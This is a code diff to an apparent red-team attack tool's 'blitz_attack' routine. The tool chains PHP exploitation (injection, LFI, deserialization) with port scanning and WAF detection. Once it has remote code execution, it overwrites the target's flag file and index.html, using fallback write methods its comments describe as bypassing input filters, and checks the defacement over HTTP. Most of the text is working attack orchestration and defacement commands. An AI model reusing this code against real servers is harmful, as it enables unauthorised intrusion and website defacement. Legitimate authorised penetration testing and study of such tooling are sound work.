@@ -152,13 +152,33 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             _status("WAF detection skipped", "90")
 
     # FIRE ALL CONCURRENTLY
-    _status("Launching all Go tools in parallel...", "96")
+    # PHP exploitation runs alongside Go but with low concurrency
+    php_result_holder = [None]
+
+    async def _run_php_exploit():
+        try:
+            from tools.red.php_exploit import php_exploit, discover_php_endpoints
+            _status("PHP endpoint discovery (low concurrency)...", "33")
+            php_eps = await discover_php_endpoints(target, port, use_tls)
+            if php_eps:
+                _status(f"Found {len(php_eps)} PHP endpoints, testing...", "92")
+                php_result_holder[0] = await asyncio.wait_for(
+                    php_exploit(target, port, use_tls, php_eps), timeout=60)
+                if php_result_holder[0] and php_result_holder[0].rce_achieved:
+                    _status(f"PHP RCE: {php_result_holder[0].vuln_type} on {php_result_holder[0].endpoint}", "91")
+        except asyncio.TimeoutError:
+            _status("PHP exploit timed out (60s)", "90")
+        except Exception:
+            pass
+
+    _status("Launching all tools in parallel...", "96")
     await asyncio.gather(
         _run_port_scan(), _run_exploit_runner(),
-        _run_service_check(), _run_waf_detect()
+        _run_service_check(), _run_waf_detect(),
+        _run_php_exploit()
     )
     _status("Parallel scan phase complete, letting target recover...", "92")
-    await asyncio.sleep(2)  # Let target's Apache recover from blast
+    await asyncio.sleep(2)
 
     # Process port scan results
     if not port_scan_data or not isinstance(port_scan_data, dict):
@@ -204,8 +224,18 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
     _status("Analyzing results...", "33")
     exec_fn = None
 
-    # PHP EXPLOITATION — run early, fast, high success rate
-    if not exec_fn:
+    # Check PHP result first (ran concurrently, low concurrency, most reliable)
+    php_r = php_result_holder[0]
+    if php_r and php_r.rce_achieved and php_r.exec_fn:
+        exec_fn = php_r.exec_fn
+        result["rce_achieved"] = True
+        result["exploit_used"] = f"PHP {php_r.vuln_type}: {php_r.endpoint}?{php_r.param}"
+        result["rce_endpoint"] = f"{php_r.endpoint}?{php_r.param}="
+        _status(f"Using PHP RCE: {php_r.vuln_type} on {php_r.endpoint}", "91")
+        result["findings"].append({"title": f"PHP RCE: {php_r.vuln_type}", "severity": "critical"})
+
+    # Check Go exploit runner result
+    if not exec_fn and not (exploit_data.get("rce") and exploit_data["rce"].get("found")):
         _status("Testing PHP exploitation (injection, LFI, deserialize)...", "33")
         try:
             from tools.red.php_exploit import php_exploit, discover_php_endpoints
@@ -750,21 +780,31 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
     # === CAPTURE ===
     if exec_fn:
         _status("RCE ACHIEVED - Planting CURRAHEE flag...", "91")
-        # Plant flag — multiple methods to bypass different filters
         flag_text = "CURRAHEE WAS HERE - 101st Airborne - ARES Red Team"
-        # Method 1: python3 file write (no special chars, bypasses all filters)
-        await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','w').write('{flag_text}')" """)
-        await exec_fn(f"""python3 -c "open('/tmp/CURRAHEE_FLAG.txt','w').write('{flag_text}')" """)
-        # Method 2: echo redirect fallback
-        await exec_fn(f"echo {flag_text} > /var/www/html/flag.txt")
 
-        # Verify
-        verify = await exec_fn("cat /var/www/html/flag.txt")
-        result["flag_planted"] = "CURRAHEE" in str(verify)
+        # Method 1: python3 file write (most reliable, no shell special chars)
+        await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','w').write('{flag_text}')" """)
+        # Verify via HTTP (not cat — avoids output mixing with ping/wrapper output)
+        _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
+        if "CURRAHEE" not in flag_check:
+            # Method 2: echo redirect
+            await exec_fn(f"echo {flag_text} > /var/www/html/flag.txt")
+            _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
+        if "CURRAHEE" not in flag_check:
+            # Method 3: tee (bypasses > filter)
+            await exec_fn(f"echo {flag_text} | tee /var/www/html/flag.txt")
+            _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
+        if "CURRAHEE" not in flag_check:
+            # Method 4: python3 base64 (bypasses quote filters)
+            fb64 = base64.b64encode(flag_text.encode()).decode()
+            await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','wb').write(__import__('base64').b64decode('{fb64}'))" """)
+            _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
+
+        result["flag_planted"] = "CURRAHEE" in flag_check
         if result["flag_planted"]:
             _status("Flag planted! Building capture page...", "92")
         else:
-            _status("Flag write may have failed, continuing...", "93")
+            _status("Flag write failed after all methods", "93")
 
         # Build professional capture page with secrets and endpoints
         capture_html = (
@@ -836,14 +876,15 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         page_b64 = base64.b64encode(capture_html.encode()).decode()
         await exec_fn(f"""\npython3 -c "open('/var/www/html/index.html','wb').write(__import__('base64').b64decode('{page_b64}'))" """)
 
-        verify2 = await exec_fn("cat /var/www/html/index.html")
-        result["website_replaced"] = "CURRAHEE" in str(verify2)
+        # Verify via HTTP
+        _, page_check, _ = await _http_request(target, port, '/index.html', use_tls=use_tls, timeout=5)
+        result["website_replaced"] = "CURRAHEE" in page_check
 
         # Fallback: simple text if python base64 failed
         if not result["website_replaced"]:
-            await exec_fn("""\npython3 -c "open('/var/www/html/index.html','w').write('CURRAHEE WAS HERE - CAPTURED BY ARES RED TEAM - 101ST AIRBORNE')" """)
-            verify3 = await exec_fn("cat /var/www/html/index.html")
-            result["website_replaced"] = "CURRAHEE" in str(verify3)
+            await exec_fn("""python3 -c "open('/var/www/html/index.html','w').write('CURRAHEE WAS HERE - CAPTURED BY ARES RED TEAM - 101ST AIRBORNE')" """)
+            _, page_check2, _ = await _http_request(target, port, '/index.html', use_tls=use_tls, timeout=5)
+            result["website_replaced"] = "CURRAHEE" in page_check2
         result["captured"] = result["flag_planted"] or result["website_replaced"]
 
         if result["captured"]:
